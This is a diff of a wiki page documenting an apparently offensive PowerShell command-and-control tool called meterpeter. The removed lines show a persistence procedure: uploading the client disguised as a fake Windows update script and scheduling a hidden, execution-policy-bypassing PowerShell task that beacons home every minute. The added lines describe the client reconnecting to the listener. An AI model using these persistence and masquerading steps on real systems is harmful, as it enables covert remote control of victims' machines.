@@ -94,18 +94,10 @@ Syntax:
 ```
 ![2](https://user-images.githubusercontent.com/23490060/89056372-d3f4bf00-d353-11ea-8241-36d20e24cc15.png)
 
+3º - **`:meterpeter> exit`** <= Exit meterpeter C2 and put it on Listenner Mode (use the same **`IP|Port|Obfuscation`**)<br />
 
-
-
-2º - **` - Upload Local File: Update-KB4524147.ps1`**<= upload Client.ps1 to TMP folder<br /><br />
-
-3º - **`:meterpeter:Adv:Task> create`**<= Create a new remote task.<br />
-4º - **` - Input TaskName to create: BeaconHome`** <= TaskName to be Created.<br />
-5º - **` - Input Interval (in minuts): 1`** <= beacon Home with 1 minute of interval.<br />
-6º - **` - Task Duration (from 1 TO 9 Hours): 1`** <= Remote Task duration.<br />
-7º - **` - Input Command|Binary Path: powershell -exec Bypass -w 1 -File C:\Users\pedro\AppData\Local\Temp\Update-KB4524147.ps1`**<br /><br />
-
-8º - **`:meterpeter> exit`** <= Exit meterpeter C2 and put it on Listenner Mode (use the same **`IP|Port|Obfuscation`**)<br />
+4º - After One minute of waiting ... we get the Client.ps1 connection back.<br />
+![7](https://user-images.githubusercontent.com/23490060/88976928-da802980-d2b4-11ea-98db-26a6b61e17f5.png)<br /><br />
 
 - **[Jump To Top](https://github.com/r00t-3xp10it/meterpeter/wiki/meterpeter---client-standalone-executable#description)**<br />
 
